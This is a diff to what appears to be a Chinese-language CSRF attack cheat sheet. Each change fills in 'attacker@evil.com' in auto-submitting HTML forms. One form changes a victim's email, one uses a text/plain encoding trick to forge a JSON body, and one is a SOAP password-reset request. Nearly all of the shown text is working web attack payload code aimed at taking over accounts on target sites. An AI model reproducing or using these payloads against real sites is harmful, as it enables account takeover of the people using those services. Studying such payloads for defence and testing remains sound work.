@@ -27,8 +27,8 @@
 <!-- 自动提交表单 -->
 <html><body>
 <form id="csrf" action="https://target.com/api/change-email" method="POST">
-  <input type="hidden" name="email" value="<EMAIL-REDACTED>">
-  <input type="hidden" name="confirm" value="<EMAIL-REDACTED>">
+  <input type="hidden" name="email" value="attacker@evil.com">
+  <input type="hidden" name="confirm" value="attacker@evil.com">
 </form>
 <script>document.getElementById('csrf').submit();</script>
 </body></html>
@@ -56,10 +56,10 @@
 ```html
 <!-- 方法1：enctype=text/plain（服务器容忍时，不触发预检，跨站POST可带表单体） -->
 <form action="https://target.com/api/update-profile" method="POST" enctype="text/plain">
-  <input name='{"email":"<EMAIL-REDACTED>","x":"' value='"}'>
+  <input name='{"email":"attacker@evil.com","x":"' value='"}'>
 </form>
 <script>document.forms[0].submit();</script>
-<!-- 实际提交body: {"email":"<EMAIL-REDACTED>","x":"="} -->
+<!-- 实际提交body: {"email":"attacker@evil.com","x":"="} -->
 <!-- 变体：服务器若不校验Content-Type只解析body，可构造合法JSON -->
 
 <!-- 方法2：JSON前加前缀绕过（XSSI防御反噬） -->
@@ -115,7 +115,7 @@
 ### 3.8 SOAP/XML CSRF
 ```html
 <form action="https://target.com/soap/service" method="POST" enctype="text/plain">
-  <input name='<?xml version="1.0"?><soap:Envelope><soap:Body><ResetPassword><email><EMAIL-REDACTED></email></ResetPassword></soap:Body></soap:Envelope><!--' value='-->'>
+  <input name='<?xml version="1.0"?><soap:Envelope><soap:Body><ResetPassword><email>attacker@evil.com</email></ResetPassword></soap:Body></soap:Envelope><!--' value='-->'>
 </form>
 <script>document.forms[0].submit();</script>
 ```
